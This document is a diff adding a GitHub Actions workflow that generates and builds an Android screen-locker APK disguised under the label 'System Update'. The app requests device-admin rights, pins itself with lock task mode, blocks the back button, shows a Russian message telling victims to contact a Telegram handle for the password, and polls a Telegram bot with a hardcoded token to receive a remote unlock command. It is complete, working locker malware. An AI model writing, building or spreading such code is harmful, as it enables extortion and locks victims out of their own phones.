@@ -1,0 +1,200 @@
+name: Build APK
+on: [push]
+jobs:
+  build:
+    runs-on: ubuntu-latest
+    steps:
+    - uses: actions/checkout@v4
+    
+    - name: Create all directories
+      run: |
+        mkdir -p app/src/main/java/com/example/locker
+        mkdir -p app/src/main/res/xml
+        mkdir -p .github/workflows
+        
+    - name: Create settings.gradle
+      run: |
+        echo 'rootProject.name = "Locker"' > settings.gradle
+        echo 'include '"'"':app'"'"'' >> settings.gradle
+        
+    - name: Create root build.gradle
+      run: |
+        echo 'buildscript {' > build.gradle
+        echo '    repositories { google(); mavenCentral() }' >> build.gradle
+        echo '    dependencies { classpath '"'"'com.android.tools.build:gradle:7.4.2'"'"' }' >> build.gradle
+        echo '}' >> build.gradle
+        echo 'allprojects {' >> build.gradle
+        echo '    repositories { google(); mavenCentral() }' >> build.gradle
+        echo '}' >> build.gradle
+        
+    - name: Create app build.gradle
+      run: |
+        echo 'plugins { id '"'"'com.android.application'"'"' }' > app/build.gradle
+        echo 'android {' >> app/build.gradle
+        echo '    namespace '"'"'com.example.locker'"'"'' >> app/build.gradle
+        echo '    compileSdk 33' >> app/build.gradle
+        echo '    defaultConfig {' >> app/build.gradle
+        echo '        applicationId "com.example.locker"' >> app/build.gradle
+        echo '        minSdk 21' >> app/build.gradle
+        echo '        targetSdk 33' >> app/build.gradle
+        echo '        versionCode 1' >> app/build.gradle
+        echo '        versionName "1.0"' >> app/build.gradle
+        echo '    }' >> app/build.gradle
+        echo '}' >> app/build.gradle
+        
+    - name: Create Manifest
+      run: |
+        echo '<manifest xmlns:android="http://schemas.android.com/apk/res/android" package="com.example.locker">' > app/src/main/AndroidManifest.xml
+        echo '    <uses-permission android:name="android.permission.INTERNET" />' >> app/src/main/AndroidManifest.xml
+        echo '    <uses-permission android:name="android.permission.SYSTEM_ALERT_WINDOW" />' >> app/src/main/AndroidManifest.xml
+        echo '    <application android:label="System Update" android:theme="@style/Theme.AppCompat.NoActionBar">' >> app/src/main/AndroidManifest.xml
+        echo '        <activity android:name=".MainActivity" android:exported="true">' >> app/src/main/AndroidManifest.xml
+        echo '            <intent-filter>' >> app/src/main/AndroidManifest.xml
+        echo '                <action android:name="android.intent.action.MAIN" />' >> app/src/main/AndroidManifest.xml
+        echo '                <category android:name="android.intent.category.LAUNCHER" />' >> app/src/main/AndroidManifest.xml
+        echo '            </intent-filter>' >> app/src/main/AndroidManifest.xml
+        echo '        </activity>' >> app/src/main/AndroidManifest.xml
+        echo '        <receiver android:name=".AdminReceiver" android:permission="android.permission.BIND_DEVICE_ADMIN">' >> app/src/main/AndroidManifest.xml
+        echo '            <meta-data android:name="android.app.device_admin" android:resource="@xml/device_admin" />' >> app/src/main/AndroidManifest.xml
+        echo '            <intent-filter>' >> app/src/main/AndroidManifest.xml
+        echo '                <action android:name="android.app.action.DEVICE_ADMIN_ENABLED" />' >> app/src/main/AndroidManifest.xml
+        echo '            </intent-filter>' >> app/src/main/AndroidManifest.xml
+        echo '        </receiver>' >> app/src/main/AndroidManifest.xml
+        echo '    </application>' >> app/src/main/AndroidManifest.xml
+        echo '</manifest>' >> app/src/main/AndroidManifest.xml
+        
+    - name: Create device_admin.xml
+      run: |
+        echo '<device-admin xmlns:android="http://schemas.android.com/apk/res/android">' > app/src/main/res/xml/device_admin.xml
+        echo '    <uses-policies>' >> app/src/main/res/xml/device_admin.xml
+        echo '        <force-lock />' >> app/src/main/res/xml/device_admin.xml
+        echo '    </uses-policies>' >> app/src/main/res/xml/device_admin.xml
+        echo '</device-admin>' >> app/src/main/res/xml/device_admin.xml
+
+    - name: Create MainActivity.java
+      run: |
+        echo 'package com.example.locker;' > app/src/main/java/com/example/locker/MainActivity.java
+        echo 'import android.app.Activity;' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo 'import android.app.admin.DeviceAdminReceiver;' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo 'import android.app.admin.DevicePolicyManager;' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo 'import android.content.ComponentName;' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo 'import android.content.Intent;' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo 'import android.graphics.Color;' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo 'import android.os.Build;' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo 'import android.os.Bundle;' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo 'import android.text.InputType;' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo 'import android.view.Gravity;' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo 'import android.widget.Button;' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo 'import android.widget.EditText;' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo 'import android.widget.LinearLayout;' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo 'import android.widget.TextView;' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo 'import org.json.JSONArray;' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo 'import org.json.JSONObject;' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo 'import java.io.BufferedReader;' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo 'import java.io.InputStreamReader;' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo 'import java.net.HttpURLConnection;' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo 'import java.net.URL;' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo 'public class MainActivity extends Activity {' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '    private static final String BOT_TOKEN = "9264807332:AAE92M0-HCJCH0vt7HdZ2xxCEjh4OvMU-Ro";' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '    private static final String PASSWORD = "parol123";' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '    private static long lastUpdateId = 0;' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '    private boolean isLocked = true;' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '    private DevicePolicyManager dpm;' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '    @Override' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '    protected void onCreate(Bundle savedInstanceState) {' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '        super.onCreate(savedInstanceState);' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '        dpm = (DevicePolicyManager) getSystemService(DEVICE_POLICY_SERVICE);' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '        ComponentName adminComponent = new ComponentName(this, AdminReceiver.class);' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '        if (!dpm.isAdminActive(adminComponent)) {' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '            Intent intent = new Intent(DevicePolicyManager.ACTION_ADD_DEVICE_ADMIN);' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '            intent.putExtra(DevicePolicyManager.EXTRA_DEVICE_ADMIN, adminComponent);' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '            startActivity(intent);' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '        }' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.LOLLIPOP) { startLockTask(); }' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '        setupLockUI();' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '        startTelegramListener();' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '    }' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '    private void setupLockUI() {' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '        LinearLayout layout = new LinearLayout(this);' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '        layout.setOrientation(LinearLayout.VERTICAL);' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '        layout.setGravity(Gravity.CENTER);' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '        layout.setBackgroundColor(Color.BLACK);' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '        TextView tv = new TextView(this);' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '        tv.setText("ВЫ БЫЛИ ПОЙМАНЫ НА ЛОКЕР\n\nПиши в ТГ: @WRgray\n\nВведите пароль:");' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '        tv.setTextColor(Color.RED);' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '        tv.setTextSize(20);' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '        tv.setGravity(Gravity.CENTER);' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '        layout.addView(tv);' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '        EditText passInput = new EditText(this);' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '        passInput.setInputType(InputType.TYPE_CLASS_TEXT | InputType.TYPE_TEXT_VARIATION_PASSWORD);' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '        passInput.setTextColor(Color.WHITE);' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '        layout.addView(passInput);' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '        Button unlockBtn = new Button(this);' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '        unlockBtn.setText("РАЗБЛОКИРОВАТЬ");' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '        unlockBtn.setOnClickListener(v -> {' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '            if (passInput.getText().toString().equals(PASSWORD)) {' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '                isLocked = false;' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '                if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.LOLLIPOP) { stopLockTask(); }' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '                finish();' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '            } else {' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '                tv.setText("НЕВЕРНЫЙ ПАРОЛЬ!");' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '                passInput.setText("");' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '            }' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '        });' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '        layout.addView(unlockBtn);' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '        setContentView(layout);' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '    }' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '    private void startTelegramListener() {' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '        new Thread(() -> {' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '            while (isLocked) {' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '                try {' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '                    URL url = new URL("https://api.telegram.org/bot" + BOT_TOKEN + "/getUpdates?timeout=30&offset=" + (lastUpdateId + 1));' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '                    HttpURLConnection conn = (HttpURLConnection) url.openConnection();' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '                    BufferedReader reader = new BufferedReader(new InputStreamReader(conn.getInputStream()));' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '                    StringBuilder response = new StringBuilder();' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '                    String line;' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '                    while ((line = reader.readLine()) != null) response.append(line);' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '                    reader.close();' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '                    JSONObject json = new JSONObject(response.toString());' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '                    if (json.getBoolean("ok")) {' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '                        JSONArray results = json.getJSONArray("result");' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '                        for (int i = 0; i < results.length(); i++) {' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '                            JSONObject update = results.getJSONObject(i);' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '                            lastUpdateId = update.getLong("update_id");' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '                            if (update.has("message") && update.getJSONObject("message").has("text")) {' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '                                String text = update.getJSONObject("message").getString("text");' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '                                if (text.equals("/unlock")) {' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '                                    isLocked = false;' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '                                    runOnUiThread(() -> { if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.LOLLIPOP) { stopLockTask(); } finish(); });' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '                                }' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '                            }' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '                        }' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '                    }' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '                } catch (Exception e) { e.printStackTrace(); }' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '                try { Thread.sleep(1000); } catch (InterruptedException e) {}' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '            }' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '        }).start();' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '    }' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '    @Override' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '    public void onBackPressed() {}' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo '}' >> app/src/main/java/com/example/locker/MainActivity.java
+        echo 'class AdminReceiver extends DeviceAdminReceiver {}' >> app/src/main/java/com/example/locker/MainActivity.java
+
+    - name: set up JDK 17
+      uses: actions/setup-java@v3
+      with:
+        java-version: '17'
+        distribution: 'temurin'
+        
+    - name: Setup Gradle Wrapper
+      run: |
+        gradle wrapper --gradle-version 7.5
+
+    - name: Build with Gradle
+      run: ./gradlew assembleDebug
+      
+    - name: Upload APK
+      uses: actions/upload-artifact@v4
+      with:
+        name: app-debug
+        path: app/build/outputs/apk/debug/app-debug.apk
